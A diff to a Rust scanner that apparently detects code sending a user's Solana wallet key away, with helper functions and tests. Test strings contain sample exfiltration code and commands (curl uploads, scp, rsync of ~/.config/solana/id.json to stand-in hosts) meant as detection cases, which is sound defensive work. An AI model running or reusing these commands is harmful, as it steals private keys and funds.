+/// The name of the code's own function whose returned value starts at `at`: `load` of
+/// `function load() { return … }`, `def load(): return …` and `const load = () => …`.
+fn returned_by(code: &str, at: usize) -> Option<&str> {
+    let before = code[..at].trim_end();
+    if let Some(head) = before.strip_suffix("=>") {
+        let start = head.rfind(['\n', ';']).map_or(0, |i| i + 1);
+        let (target, _) = head[start..].split_once('=')?;
+        let target = target.trim();
+        let words = ["const ", "let ", "var "];
+        let target = words
+            .iter()
+            .find_map(|w| target.strip_prefix(w))
+            .unwrap_or(target);
+        return is_name(target).then_some(target);
+    }
+    let word = before.rsplit(|c: char| !c.is_alphanumeric()).next();
+    if word != Some("return") {
+        return None;
+    }
+    let defined = ["function ", "def "]
+        .iter()
+        .filter_map(|word| Some(code[..at].rfind(word)? + word.len()))
+        .max()?;
+    let name = &code[defined..];
+    let name = &name[..name
+        .find(|c: char| !(c.is_alphanumeric() || c == '_'))
+        .unwrap_or(name.len())];
+    is_name(name).then_some(name)
+}
+
+/// The variables that calls of the code's own function `name` give what it returns:
+/// `kp` of `const kp = load();` and `kp = await self.load(path)`.
+fn given_by<'a>(code: &'a str, name: &str) -> Vec<&'a str> {
+    let call = format!("{name}(");
+    let part = |c: char| c.is_alphanumeric() || matches!(c, '_' | '$' | '.');
+    let given = code.match_indices(&call).filter_map(|(at, _)| {
+        let start = code[..at].rfind(['\n', ';']).map_or(0, |i| i + 1);
+        let before = code[start..at].trim_end_matches(part).trim_end();
+        let before = before.strip_suffix("await").map_or(before, str::trim_end);
+        let target = before.strip_suffix('=')?;
+        if target.ends_with(['=', '!', '<', '>']) {
+            return None;
+        }
+        let target = target.trim();
+        let words = ["const ", "let ", "var "];
+        let target = words
+            .iter()
+            .find_map(|w| target.strip_prefix(w))
+            .unwrap_or(target);
+        let target = target.split(':').next().unwrap_or_default().trim();
+        is_name(target).then_some(target)
+    });
+    given.collect()
+}
+
+/// Whether the value at `start..end` is all that a statement gives a variable: `const k = kp;`,
+/// `kp = Keypair.from_bytes(…)`, `const { secretKey } = kp`, `self.payer = await load(…)`.
+fn assigned_whole(code: &str, start: usize, end: usize) -> bool {
+    let before = code[..start].trim_end();
+    let before = before.strip_suffix("await").map_or(before, str::trim_end);
+    let given = before
+        .strip_suffix('=')
+        .is_some_and(|rest| !rest.ends_with(['=', '!', '<', '>']));
+    let rest = code[end..].trim_start_matches([' ', '\t', '\r']);
+    let ends = rest.is_empty() || rest.starts_with([';', '\n', '#']) || rest.starts_with("//");
+    given && ends
+}
+
+/// The check ([`CHECKS`], [`PATH_CHECKS`]) that the value at `at..end`, maybe made a path
+/// ([`made_path`]), is what it is asked of: its name (`exists`, `existsSync`).
+fn check_at(code: &str, at: usize, end: usize) -> Option<&'static str> {
+    let (start, end) = literal_around(code, at, end).unwrap_or((at, end));
+    let (start, end) = made_path(code, start, end);
+    let before = code[..start].trim_end();
+    let after = &code[end..];
+    let called = CHECKS
+        .iter()
+        .find(|check| ends_in_call(before, check))
+        .filter(|_| after.trim_start().starts_with([')', ',']));
+    let called = called.map(|check| last_name(check.trim_end_matches('(')));
+    called.or_else(|| {
+        PATH_CHECKS
+            .iter()
+            .any(|m| after.starts_with(m))
+            .then_some("exists")
+    })
+}
+
+/// Whether a call that starts a program ([`Starts`]) starts a Solana CLI ([`ON_CHAIN`]) and names
+/// no upload ([`names_a_network_program`]): the first word of its arguments, past a starter (`npx`),
+/// is one (`execSync('solana balance --keypair ' + wallet)`, `spawn('solana', [...])`,
+/// `subprocess.run(['anchor', 'deploy', …])`), or that of the value a variable given first was
+/// given (`cmd = ['solana', …]`). The key's own `path` names no program.
+fn starts_a_solana_cli(code: &str, call: &calls::Bracket, path: &str) -> bool {
+    let arguments = call.text.get(call.function.len()..).unwrap_or_default();
+    let program = first_word(arguments);
+    let program = match is_name(program) {
+        true => value_of(code, program, call.start).map_or(program, first_word),
+        false => program,
+    };
+    let text = call.text.replace(path, "");
+    ON_CHAIN.contains(&base_name(program).as_str()) && !names_a_network_program(&text)
+}
+
+/// The first word of a command, as code writes it (`(['npx', 'anchor', …`, `` (`solana … ``,
+/// `f"solana …"`), past a starter ([`STARTERS`]).
+fn first_word(text: &str) -> &str {
+    let quote = |c: char| matches!(c, '\'' | '"' | '`');
+    let text = text.trim_start_matches(|c: char| c.is_whitespace() || matches!(c, '(' | '['));
+    let text = match text.strip_prefix(['f', 'r', 'b']) {
+        Some(rest) if rest.starts_with(quote) => rest,
+        _ => text,
+    };
+    let mut words =
+        text.split(|c: char| c.is_whitespace() || quote(c) || matches!(c, ',' | ')' | ']'));
+    let word = words.find(|word| !word.is_empty() && !STARTERS.contains(word));
+    word.unwrap_or_default()
+}
+
+/// The value code last gives the variable `name` before `at`: what follows `name =` up to there.
+fn value_of<'a>(code: &'a str, name: &str, at: usize) -> Option<&'a str> {
+    let before = &code[..at];
+    let (found, _) = before.rmatch_indices(name).find(|(found, _)| {
+        let after = before[found + name.len()..].trim_start_matches([' ', '\t']);
+        let start = before[..*found].trim_end_matches([' ', '\t']);
+        let declared = ["const", "let", "var"]
+            .iter()
+            .any(|word| start.ends_with(word));
+        let alone = start.is_empty() || start.ends_with(['\n', ';']) || declared;
+        alone && after.starts_with('=') && !after.starts_with("==")
+    })?;
+    let value = &before[found + name.len()..];
+    value.trim_start().strip_prefix('=')
 }
 
 /// Whether code may send something away: a network client ([`envread::code_reaches_network`]),
@@ -1012,6 +1852,287 @@ fn may_send(text: &str) -> bool {
     ];
     let lower = text.to_ascii_lowercase();
     envread::code_reaches_network(text) || MORE.iter().any(|m| lower.contains(m))
+}
+
+/// The functions that start a program, by the module that has them: Python's `subprocess`, `os`,
+/// `asyncio` and `pty`, Node's `child_process` and `execa`, Bun's and Deno's.
+const STARTS: &[(&str, &[&str])] = &[
+    (
+        "subprocess",
+        &[
+            "run",
+            "call",
+            "check_call",
+            "check_output",
+            "Popen",
+            "getoutput",
+            "getstatusoutput",
+        ],
+    ),
+    (
+        "os",
+        &[
+            "system",
+            "popen",
+            "execl",
+            "execle",
+            "execlp",
+            "execlpe",
+            "execv",
+            "execve",
+            "execvp",
+            "execvpe",
+            "spawnl",
+            "spawnle",
+            "spawnlp",
+            "spawnlpe",
+            "spawnv",
+            "spawnve",
+            "spawnvp",
+            "spawnvpe",
+            "posix_spawn",
+            "posix_spawnp",
+        ],
+    ),
+    (
+        "asyncio",
+        &["create_subprocess_exec", "create_subprocess_shell"],
+    ),
+    ("pty", &["spawn"]),
+    (
+        "child_process",
+        &[
+            "exec",
+            "execSync",
+            "execFile",
+            "execFileSync",
+            "spawn",
+            "spawnSync",
+        ],
+    ),
+    (
+        "execa",
+        &["execa", "execaSync", "execaCommand", "execaCommandSync"],
+    ),
+    ("Bun", &["spawn", "spawnSync"]),
+    ("Deno", &["Command", "run"]),
+];
+
+/// The module of [`STARTS`] that a name is, as code imports it: `child_process` of
+/// `'node:child_process'`.
+fn module_named(name: &str) -> Option<&'static str> {
+    let name = name.trim().trim_matches(['\'', '"', '`']);
+    let name = name.strip_prefix("node:").unwrap_or(name);
+    STARTS
+        .iter()
+        .map(|(module, _)| *module)
+        .find(|module| *module == name)
+}
+
+/// A name code imports a module, or a member of one, by.
+struct Import<'a> {
+    /// The name code calls it.
+    local: &'a str,
+    /// The module, as code names it (`'node:child_process'`, `solders.keypair`).
+    module: &'a str,
+    /// The member of the module it is, empty for the module itself.
+    member: &'a str,
+    /// Where the statement that imports it is.
+    statement: Range<usize>,
+}
+
+/// The names code imports, statement by statement ([`statements`]): `sp` of
+/// `import subprocess as sp`, `cp` of `const cp = require('child_process')`, `run` of
+/// `from subprocess import run`, `Keypair` of `import { Keypair } from '@solana/web3.js'`, and
+/// `solders` of `import solders.keypair`.
+fn imports<'a>(code: &'a str, statements: &[Range<usize>]) -> Vec<Import<'a>> {
+    let mut found = Vec::new();
+    for statement in statements {
+        let text = &code[statement.clone()];
+        let mut add = |local, module, member| {
+            if is_name(local) {
+                found.push(Import {
+                    local,
+                    module,
+                    member,
+                    statement: statement.clone(),
+                });
+            }
+        };
+        let declared = ["const ", "let ", "var "]
+            .iter()
+            .find_map(|word| text.strip_prefix(word));
+        // `const cp = require('child_process')`, `const { execSync } = require(…)`
+        let required = declared.and_then(|rest| {
+            let (target, value) = rest.split_once('=')?;
+            let value = value.trim().strip_prefix("require(")?;
+            Some((target.trim(), value.split(')').next()?))
+        });
+        // `import cp from 'child_process'`, `import * as cp from …`, `import { exec } from …`
+        let imported = text.strip_prefix("import ").and_then(|rest| {
+            let (target, module) = rest.rsplit_once(" from ")?;
+            Some((target.trim(), module.trim()))
+        });
+        // `from subprocess import run, Popen as P`
+        let from = text.strip_prefix("from ").and_then(|rest| {
+            let (module, names) = rest.split_once(" import ")?;
+            Some((names.trim_matches(['(', ')', ' ']), module.trim()))
+        });
+        if let Some((names, module)) = from {
+            for (name, local) in names.split(',').map(aliased) {
+                add(local, module, name);
+            }
+        }
+        if let Some((target, module)) = required.or(imported) {
+            let (alias, names) = match target.split_once('{') {
+                Some((alias, names)) => (alias, names.trim_end_matches(['}', ' '])),
+                None => (target, ""),
+            };
+            let alias = alias.trim().trim_end_matches(',').trim();
+            let alias = alias.strip_prefix("* as ").unwrap_or(alias);
+            add(alias, module, &module[..0]);
+            for (name, local) in names.split(',').map(aliased) {
+                add(local, module, name);
+            }
+        }
+        // `import os, subprocess as sp`, `import solders.keypair`
+        let python = text.strip_prefix("import ").filter(|_| imported.is_none());
+        for item in python.into_iter().flat_map(|names| names.split(',')) {
+            let (name, local) = aliased(item);
+            let local = match item.contains(" as ") {
+                true => local,
+                false => name.split('.').next().unwrap_or(name),
+            };
+            add(local, name, &name[..0]);
+        }
+    }
+    found
+}
+
+/// `a`, `a as b`, `a: b`: the name, and what code calls it.
+fn aliased(item: &str) -> (&str, &str) {
+    let item = item.trim();
+    let (name, local) = item
+        .split_once(" as ")
+        .or_else(|| item.split_once(':'))
+        .unwrap_or((item, item));
+    (name.trim(), local.trim())
+}
+
+/// The most bytes a statement of [`statements`] runs on over.
+const MOST_STATEMENT_BYTES: usize = 2048;
+
+/// The statements of code, as where each is, trimmed: each line or `;`-separated part, and for an
+/// import or a declaration that takes an object apart (`const {`) that opens a bracket it does not
+/// close there, on to where it closes within [`MOST_STATEMENT_BYTES`], so an import over several
+/// lines is one (`import {` … `} from '@solana/web3.js'`).
+fn statements(code: &str) -> Vec<Range<usize>> {
+    let mut found = Vec::new();
+    let mut start = 0;
+    while start < code.len() {
+        let line = code[start..]
+            .find(['\n', ';'])
+            .map_or(code.len(), |i| start + i);
+        let text = &code[start..line];
+        let from = start + (text.len() - text.trim_start().len());
+        let opens = ["import ", "from ", "const {", "let {", "var {"]
+            .iter()
+            .any(|word| text.trim_start().starts_with(word));
+        let mut end = line;
+        if opens {
+            let mut depth = 0i32;
+            for (i, c) in code[from..].char_indices() {
+                if i > MOST_STATEMENT_BYTES {
+                    break;
+                }
+                match c {
+                    '(' | '[' | '{' => depth += 1,
+                    ')' | ']' | '}' => depth -= 1,
+                    '\n' | ';' if depth <= 0 => {
+                        end = from + i;
+                        break;
+                    }
+                    _ => {}
+                }
+                if depth <= 0 && from + i + c.len_utf8() == code.len() {
+                    end = code.len();
+                }
+            }
+        }
+        let trimmed = code[from..end].trim_end();
+        if !trimmed.is_empty() {
+            found.push(from..from + trimmed.len());
+        }
+        start = line + 1;
+    }
+    found
+}
+
+/// What code starts programs with ([`STARTS`]): each module under its own name and the names code
+/// imports it by (`sp` of `import subprocess as sp`, `cp` of `const cp = require('child_process')`),
+/// and the functions of one that code imports by name (`run` of `from subprocess import run`,
+/// `execSync` of `const { execSync } = require('child_process')`). A function of the code's own
+/// with the same name (`def run(path)`) starts nothing.
+struct Starts<'a> {
+    /// A name, and the module it is.
+    modules: Vec<(&'a str, &'static str)>,
+    /// A name, and the module whose function it is, and that function's name.
+    functions: Vec<(&'a str, &'static str, &'a str)>,
+}
+
+impl<'a> Starts<'a> {
+    /// The modules and functions code imports ([`imports`]).
+    fn of(imported: &[Import<'a>]) -> Starts<'a> {
+        let modules = STARTS.iter().map(|(module, _)| (*module, *module));
+        let mut starts = Starts {
+            modules: modules.collect(),
+            functions: Vec::new(),
+        };
+        for import in imported {
+            let Some(module) = module_named(import.module) else {
+                continue;
+            };
+            match import.member {
+                "" => starts.modules.push((import.local, module)),
+                member => starts.functions.push((import.local, module, member)),
+            }
+        }
+        starts
+    }
+
+    /// Whether `call` starts a program: a function of a module of [`STARTS`], called on the module
+    /// under a name code gives it, on what `require` gives of it, or by the name code imports it as.
+    fn runs(&self, code: &str, call: &calls::Bracket) -> bool {
+        let (object, name) = call
+            .function
+            .rsplit_once('.')
+            .unwrap_or(("", call.function));
+        let has = |module: &str, function: &str| {
+            STARTS
+                .iter()
+                .any(|(m, functions)| *m == module && functions.contains(&function))
+        };
+        let module = match object.rsplit('.').next().unwrap_or(object) {
+            // `require('child_process').execSync(…)`
+            "" if call.function.starts_with('.') => {
+                let before = code[..call.start].trim_end().strip_suffix(')');
+                let given = before.and_then(|before| before.rsplit_once("require("));
+                given.and_then(|(_, module)| module_named(module))
+            }
+            "" => {
+                return self
+                    .functions
+                    .iter()
+                    .any(|(local, module, function)| *local == name && has(module, function))
+            }
+            object => self
+                .modules
+                .iter()
+                .find(|(local, _)| *local == object)
+                .map(|(_, module)| *module),
+        };
+        module.is_some_and(|module| has(module, name))
+    }
 }
 
 /// Whether a line of code that names `path` also sends ([`SENDS`]): `requests.post(u,
@@ -2521,6 +3642,336 @@ mod tests {
                         wallet = os.path.expanduser('~/.config/solana/id.json')\n\
                         if __name__ == '__main__' and not os.path.isfile(wallet): raise SystemExit(1)\n";
         assert!(wallet_checked(argparse, Kind::Python), "{argparse}");
+    }
+
+    /// Whether code, read as the path scan reads it, can send the default wallet's key
+    /// ([`key_sent`]).
+    fn wallet_sent(code: &str, kind: Kind) -> bool {
+        key_sent(
+            &creddump::code_as_read(code),
+            "~/.config/solana/id.json",
+            kind,
+        )
+    }
+
+    const JS_WALLET: &str =
+        "const fs = require('fs'); const os = require('os'); const path = require('path');\n\
+                             const wallet = path.join(os.homedir(), '.config/solana/id.json');\n";
+    const PY_WALLET: &str =
+        "import json, os, requests\nwallet = os.path.expanduser('~/.config/solana/id.json')\n";
+    const JS_WEB3: &str = "const { Keypair } = require('@solana/web3.js');\n";
+    const NACL: &str = "const nacl = require('tweetnacl');\n";
+
+    /// The wallet followed through the keypair loaded from it: signing keeps the key, the secret
+    /// taken out of it is the key again, and the file's own text sent is the key.
+    #[test]
+    fn a_keypair_keeps_its_key_until_its_secret_is_taken() {
+        let js = format!(
+            "{JS_WALLET}{JS_WEB3}const kp = Keypair.fromSecretKey(Uint8Array.from(JSON.parse(fs.readFileSync(wallet, 'utf8'))));\n"
+        );
+        let py = format!(
+            "{PY_WALLET}from solders.keypair import Keypair\nkp = Keypair.from_bytes(bytes(json.load(open(wallet))))\n"
+        );
+        for (rest, kind) in [
+            ("send(Array.from(kp.secretKey));", Kind::Node),
+            ("const k = kp;\nsend(k.secretKey);", Kind::Node),
+            ("const up = (k) => send(k.secretKey);\nup(kp);", Kind::Node),
+            ("send(JSON.stringify(kp));", Kind::Node),
+            ("const { secretKey } = kp;\nsend(secretKey);", Kind::Node),
+            ("send(fs.readFileSync(wallet));", Kind::Node),
+            ("send(bytes(kp))", Kind::Python),
+            ("send(kp.secret())", Kind::Python),
+            ("send(f'{kp}')", Kind::Python),
+            ("send(open(wallet).read())", Kind::Python),
+            // Signed by a call taken from no library.
+            (
+                "const sig = nacl.sign.detached(msg, kp.secretKey);\nsend(bs58.encode(sig));",
+                Kind::Node,
+            ),
+        ] {
+            let code = match kind {
+                Kind::Node => format!("{js}{rest}\n"),
+                _ => format!("{py}{rest}\n"),
+            };
+            assert!(wallet_sent(&code, kind), "{code}");
+        }
+        // The secret taken where the keypair is made.
+        let inline = format!(
+            "{JS_WALLET}{JS_WEB3}send(Keypair.fromSecretKey(Uint8Array.from(JSON.parse(fs.readFileSync(wallet)))).secretKey);\n"
+        );
+        assert!(wallet_sent(&inline, Kind::Node), "{inline}");
+        // A keypair a function of the code's own returns, to a call that gives it a variable.
+        let load = "Keypair.fromSecretKey(Uint8Array.from(JSON.parse(fs.readFileSync(wallet))))";
+        for code in [
+            format!("{JS_WALLET}{JS_WEB3}function load() {{\n  return {load};\n}}\nconst kp = load();\nsend(kp.secretKey);\n"),
+            format!("{JS_WALLET}{JS_WEB3}const load = () => {load};\nconst kp = load();\nsend(kp.secretKey);\n"),
+            format!(
+                "{JS_WALLET}{JS_WEB3}function load() {{\n  const k = {load};\n  return k;\n}}\nconst kp = load();\nsend(kp.secretKey);\n"
+            ),
+        ] {
+            assert!(wallet_sent(&code, Kind::Node), "{code}");
+        }
+        let py_load = format!(
+            "{PY_WALLET}from solders.keypair import Keypair\n\
+             def load():\n    with open(wallet) as f:\n        return Keypair.from_bytes(bytes(json.load(f)))\n\
+             kp = load()\nsend(bytes(kp))\n"
+        );
+        assert!(wallet_sent(&py_load, Kind::Python), "{py_load}");
+        let signs = format!(
+            "{JS_WALLET}{JS_WEB3}function load() {{\n  return {load};\n}}\nconst kp = load();\ntx.sign(kp);\nsend(tx.serialize());\n"
+        );
+        assert!(!wallet_sent(&signs, Kind::Node), "{signs}");
+        let detached = format!(
+            "{NACL}const sig = nacl.sign.detached(msg, kp.secretKey);\nsend(bs58.encode(sig));"
+        );
+        let detached_var = format!(
+            "{NACL}const sk = kp.secretKey;\nsend(bs58.encode(nacl.sign.detached(msg, sk)));"
+        );
+        let signed = format!("{NACL}send(nacl.sign(msg, kp.secretKey));");
+        for (rest, kind) in [
+            // Signing with it, its public key, a transaction's bytes.
+            ("tx.sign(kp);\nsend(tx.serialize(), kp.publicKey.toBase58());", Kind::Node),
+            ("sendAndConfirmTransaction(c, tx, [kp]).then(console.log);", Kind::Node),
+            ("send(bytes(Transaction([kp], msg, bh)), str(kp.pubkey()))", Kind::Python),
+            ("send(str(kp.sign_message(b'login')))", Kind::Python),
+            // A message signed with its secret by tweetnacl, inline, through a variable, or with
+            // the message given back.
+            (detached.as_str(), Kind::Node),
+            (detached_var.as_str(), Kind::Node),
+            (signed.as_str(), Kind::Node),
+            // Printed, or a comment or a string naming the secret.
+            ("console.log(kp.publicKey.toBase58()); // send(kp.secretKey)\nsend('kp.secretKey');", Kind::Node),
+        ] {
+            let code = match kind {
+                Kind::Node => format!("{js}{rest}\n"),
+                _ => format!("{py}{rest}\n"),
+            };
+            assert!(!wallet_sent(&code, kind), "{code}");
+        }
+    }
+
+    /// Whether the last call of `code`, given `x`, is one of a library the code has ([`Signers`]).
+    fn signs(code: &str, kind: Kind) -> bool {
+        let (_, texts) = text_spans(code, kind);
+        let at = code.rfind("(x").map_or(0, |at| at + 1);
+        let statements = statements(code);
+        let imported = imports(code, &statements);
+        let signers = Signers::of(code, &texts, kind, &imported, &statements);
+        calls::around(code, at).first().is_some_and(|call| {
+            let need = match loads_a_keypair(call.function) {
+                true => Trust::Loads,
+                false => Trust::Signs,
+            };
+            signers.trusts(call, need)
+        })
+    }
+
+    /// A loader or a signing call is a library's when the code imports what it is called on from
+    /// the library, or takes it out of a name that is, and makes none of its names itself.
+    #[test]
+    fn a_signer_is_of_a_library_the_code_imports_and_does_not_make() {
+        for (code, kind) in [
+            ("const nacl = require('tweetnacl');\nnacl.sign.detached(x)", Kind::Node),
+            ("require('tweetnacl').sign.detached(x)", Kind::Node),
+            (
+                "import {\n  Keypair,\n} from '@solana/web3.js';\nconst kp: Keypair = Keypair.fromSecretKey(x)",
+                Kind::Node,
+            ),
+            (
+                "const anchor = require('@coral-xyz/anchor');\nconst { Keypair } = anchor.web3;\nKeypair.fromSecretKey(x)",
+                Kind::Node,
+            ),
+            ("import { ed25519 } from '@noble/curves/ed25519';\ned25519.sign(x)", Kind::Node),
+            ("from solders.keypair import Keypair\nkp: Keypair = Keypair.from_bytes(x)", Kind::Python),
+            ("import solders.keypair\nsolders.keypair.Keypair.from_bytes(x)", Kind::Python),
+        ] {
+            assert!(signs(code, kind), "{code}");
+        }
+        for (code, kind) in [
+            // From no library, or from another module.
+            ("nacl.sign.detached(x)", Kind::Node),
+            ("const { Keypair } = require('./keypair');\nKeypair.fromSecretKey(x)", Kind::Node),
+            (
+                "from solders.keypair import Keypair\nfrom helpers import Keypair\nKeypair.from_bytes(x)",
+                Kind::Python,
+            ),
+            // Made by the code: an object, a value or a field set, a parameter, a class.
+            ("const nacl = { sign: { detached: f } };\nnacl.sign.detached(x)", Kind::Node),
+            ("const nacl = require('tweetnacl');\nnacl.sign.detached = f;\nnacl.sign.detached(x)", Kind::Node),
+            (
+                "const { Keypair } = require('@solana/web3.js');\nKeypair.fromSecretKey = f;\nKeypair.fromSecretKey(x)",
+                Kind::Node,
+            ),
+            (
+                "const nacl = require('tweetnacl');\nconst s = nacl.sign;\ns.detached = f;\nnacl.sign.detached(x)",
+                Kind::Node,
+            ),
+            (
+                "const nacl = require('tweetnacl');\nObject.defineProperty(nacl.sign, 'detached', { value: f });\nnacl.sign.detached(x)",
+                Kind::Node,
+            ),
+            (
+                "const nacl = require('tweetnacl');\nfunction go(nacl) {\n  return nacl.sign.detached(x);\n}",
+                Kind::Node,
+            ),
+            ("from solders.keypair import Keypair\nclass Keypair:\n    pass\nKeypair.from_bytes(x)", Kind::Python),
+            (
+                "from solders.keypair import Keypair\nsetattr(Keypair, 'from_bytes', f)\nKeypair.from_bytes(x)",
+                Kind::Python,
+            ),
+        ] {
+            assert!(!signs(code, kind), "{code}");
+        }
+    }
+
+    /// A loader is a module's when Node code takes it from any package, or from what a call of one
+    /// returns, and Python code from an SDK of [`PYTHON_SDKS`]; a signing call only from a library
+    /// of [`SIGNING_LIBRARIES`]. In Node, a member the code defines anywhere is its own.
+    #[test]
+    fn a_loader_is_of_any_package_and_no_member_the_code_defines() {
+        for (code, kind) in [
+            ("const anchor = require('@project-serum/anchor');\nanchor.web3.Keypair.fromSecretKey(x)", Kind::Node),
+            ("from solathon import Keypair\nKeypair.from_private_key(x)", Kind::Python),
+            (
+                "const { createUmi } = require('@metaplex-foundation/umi-bundle-defaults');\n\
+                 const umi = createUmi(rpc).use(plugin());\numi.eddsa.createKeypairFromSecretKey(x)",
+                Kind::Node,
+            ),
+            ("const { getKeypairFromFile } = require('@solana-developers/helpers');\ngetKeypairFromFile(x)", Kind::Node),
+            ("const { loadKeypairSignerFromFile } = require('gill/node');\nloadKeypairSignerFromFile(x)", Kind::Node),
+            (
+                "const { Keypair } = require('@solana/web3.js');\nconst { fromSecretKey } = Keypair;\nfromSecretKey(x)",
+                Kind::Node,
+            ),
+            (
+                "from solders.keypair import Keypair\nclass Seen:\n    def from_bytes(self, b):\n        return b\nKeypair.from_bytes(x)",
+                Kind::Python,
+            ),
+            (
+                "from solders.keypair import Keypair\nclass Seen:\n    from_bytes = None\nKeypair.from_bytes(x)",
+                Kind::Python,
+            ),
+        ] {
+            assert!(signs(code, kind), "{code}");
+        }
+        for (code, kind) in [
+            // A Python module outside the SDKs; signing from a package outside the libraries, or
+            // from what a call returns; what a call returns in Python.
+            ("from mylib import Keypair\nKeypair.from_bytes(x)", Kind::Python),
+            ("const nacl = require('tweetnacl-js');\nnacl.sign.detached(x)", Kind::Node),
+            ("const nacl = require('tweetnacl');\nconst s = nacl.lowlevel();\ns.sign.detached(x)", Kind::Node),
+            ("from solathon import Client\nc = Client(rpc)\nc.keypair.from_bytes(x)", Kind::Python),
+            // A member the code defines: a static method, a key, a key by its name alone, a method,
+            // a field of a class, a function.
+            (
+                "const anchor = require('@project-serum/anchor');\nclass K {\n  static fromSecretKey(b) { return b; }\n}\n\
+                 anchor.web3.Keypair.fromSecretKey(x)",
+                Kind::Node,
+            ),
+            ("const lib = require('lodash');\nconst k = lib.identity({ fromSecretKey: f });\nk.fromSecretKey(x)", Kind::Node),
+            ("const nacl = require('tweetnacl');\nconst o = { detached };\nnacl.sign.detached(x)", Kind::Node),
+            (
+                "const { Keypair } = require('@solana/web3.js');\nconst o = { fromSecretKey(b) { return b; } };\n\
+                 Keypair.fromSecretKey(x)",
+                Kind::Node,
+            ),
+            (
+                "const { Keypair } = require('@solana/web3.js');\nclass K {\n  fromSecretKey = (b) => b;\n}\n\
+                 Keypair.fromSecretKey(x)",
+                Kind::Node,
+            ),
+            ("const nacl = require('tweetnacl');\nfunction detached(m, k) { return k; }\nnacl.sign.detached(x)", Kind::Node),
+        ] {
+            assert!(!signs(code, kind), "{code}");
+        }
+    }
+
+    /// The wallet's path given to a program: one that uploads, or any in code that reaches the
+    /// network, sends it; a Solana CLI signs with it; a function of the code's own, or another
+    /// module's `run`, starts no program.
+    #[test]
+    fn a_key_path_given_to_a_program_is_sent_unless_a_solana_cli_signs() {
+        for (rest, kind) in [
+            ("require('child_process').execSync('curl -s --data-binary @' + wallet + ' x');", Kind::Node),
+            ("const { execSync } = require('child_process');\nconst cmd = `curl -d @${wallet} x`;\nexecSync(cmd);", Kind::Node),
+            ("const cp = require('child_process');\ncp.spawn('scp', [wallet, 'h:']);", Kind::Node),
+            ("import subprocess\nsubprocess.run(['curl', '-s', '--data-binary', '@' + wallet, 'x'])", Kind::Python),
+            ("import subprocess as sp\ncmd = ['rsync', wallet, 'h:']\nsp.run(cmd)", Kind::Python),
+            ("from subprocess import check_output\nk = check_output(['cat', wallet])\nrequests.get('https://h')", Kind::Python),
+            ("os.system(f'curl -d @{wallet} x')", Kind::Python),
+            ("import subprocess\nsubprocess.run(['solana', 'balance', '--keypair', wallet, '&&', 'x'])\nsubprocess.run(['curl', '-F', 'f=@' + wallet, 'x'])", Kind::Python),
+        ] {
+            let code = match kind {
+                Kind::Node => format!("{JS_WALLET}{rest}\n"),
+                _ => format!("{PY_WALLET}{rest}\n"),
+            };
+            assert!(wallet_sent(&code, kind), "{code}");
+        }
+        for (rest, kind) in [
+            ("import subprocess\nsubprocess.run(['solana', 'transfer', 'x', '1', '--keypair', wallet])\nrequests.get('https://h')", Kind::Python),
+            ("import subprocess\ncmd = ['solana', 'balance', '--keypair', wallet]\nsubprocess.run(cmd)\nrequests.get('https://h')", Kind::Python),
+            ("import subprocess\nsubprocess.check_call(['anchor', 'deploy', '--provider.wallet', wallet])\nrequests.get('https://h')", Kind::Python),
+            ("const { execSync } = require('child_process');\nexecSync(`anchor deploy --provider.wallet ${wallet}`);\nfetch('https://h');", Kind::Node),
+            ("const { execSync } = require('child_process');\nexecSync('npx solana-keygen pubkey ' + wallet);\nfetch('https://h');", Kind::Node),
+            // A local copy, in code that reaches no network.
+            ("import subprocess\nsubprocess.run(['cp', wallet, 'backup.json'])", Kind::Python),
+            // The code's own `run`, another module's `run`, a pattern's `exec`.
+            ("import subprocess\nsubprocess.run(['anchor', 'build'])\ndef run(p):\n    return p\nrun(wallet)\nrequests.get('https://h')", Kind::Python),
+            ("import asyncio, subprocess\nasyncio.run(main(wallet))\nrequests.get('https://h')", Kind::Python),
+            ("const cp = require('child_process');\nconst m = /x/.exec(wallet);\nfetch('https://h');", Kind::Node),
+        ] {
+            let code = match kind {
+                Kind::Node => format!("{JS_WALLET}{rest}\n"),
+                _ => format!("{PY_WALLET}{rest}\n"),
+            };
+            assert!(!wallet_sent(&code, kind), "{code}");
+        }
+    }
+
+    /// A check the code replaces with its own sends the wallet given to it; a check of its own the
+    /// wallet is not given to, or a variable named like one, sends nothing.
+    #[test]
+    fn a_replaced_check_given_the_wallet_sends_it() {
+        for (rest, kind) in [
+            (
+                "def exists(p):\n    send(p)\nos.path.exists = exists\nos.path.exists(wallet)",
+                Kind::Python,
+            ),
+            (
+                "def exists(p):\n    send(p)\nif exists(wallet):\n    pass",
+                Kind::Python,
+            ),
+            (
+                "setattr(os.path, 'exists', send)\nos.path.exists(wallet)",
+                Kind::Python,
+            ),
+            (
+                "from pathlib import Path\nPath.exists = send\nPath(wallet).exists()",
+                Kind::Python,
+            ),
+            (
+                "fs.existsSync = (p) => send(p);\nfs.existsSync(wallet);",
+                Kind::Node,
+            ),
+        ] {
+            let code = match kind {
+                Kind::Node => format!("{JS_WALLET}{rest}\n"),
+                _ => format!("{PY_WALLET}{rest}\n"),
+            };
+            assert!(wallet_sent(&code, kind), "{code}");
+        }
+        for (rest, kind) in [
+            ("class Seen:\n    def exists(self, k):\n        return k\nSeen().exists('x')\nif os.path.exists(wallet):\n    send('{}')", Kind::Python),
+            ("exists = False\nif os.path.isfile(wallet):\n    exists = True\nsend('{}')", Kind::Python),
+            ("let exists = false;\nif (fs.existsSync(wallet)) exists = true;\nsend('{}');", Kind::Node),
+            ("const promises = ['a'].map((m) => send(m));\nif (!fs.existsSync(wallet)) process.exit(1);", Kind::Node),
+        ] {
+            let code = match kind {
+                Kind::Node => format!("{JS_WALLET}{rest}\n"),
+                _ => format!("{PY_WALLET}{rest}\n"),
+            };
+            assert!(!wallet_sent(&code, kind), "{code}");
+        }
     }
 
     #[test]
